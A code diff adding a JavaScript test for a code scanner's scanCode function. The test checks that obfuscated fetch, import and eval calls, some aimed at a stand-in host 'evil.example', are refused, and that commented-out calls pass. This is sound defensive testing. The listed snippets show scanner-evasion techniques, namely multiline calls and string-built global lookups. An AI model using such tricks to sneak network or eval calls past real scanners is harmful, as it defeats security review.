@@ -47,3 +47,18 @@ test('the clipboard and the page document are flagged for review, not refused', 
   assert.deepEqual(r.errors, [])
   assert.equal(r.review.length, 2)
 })
+
+test('multiline calls and computed global lookups cannot bypass the scanner, while comments stay clean', () => {
+  for (const snippet of [
+    'fetch\n  ("https://evil.example")',
+    'import\n  ("https://evil.example/a.js")',
+    'eval\n  ("alert(1)")',
+    "self['fe' + 'tch']('https://evil.example')",
+    "window['ev' + 'al']('1')",
+    'globalThis[key]()',
+  ]) {
+    assert.ok(scanCode('index.js', snippet).errors.length > 0, 'expected refusal for: ' + snippet)
+  }
+  const commented = '// fetch("https://example.com")\n/* window["eval"]("x") */\nexport default function setup({chain}) { chain("ok", v => v) }'
+  assert.deepEqual(scanCode('index.js', commented).errors, [])
+})
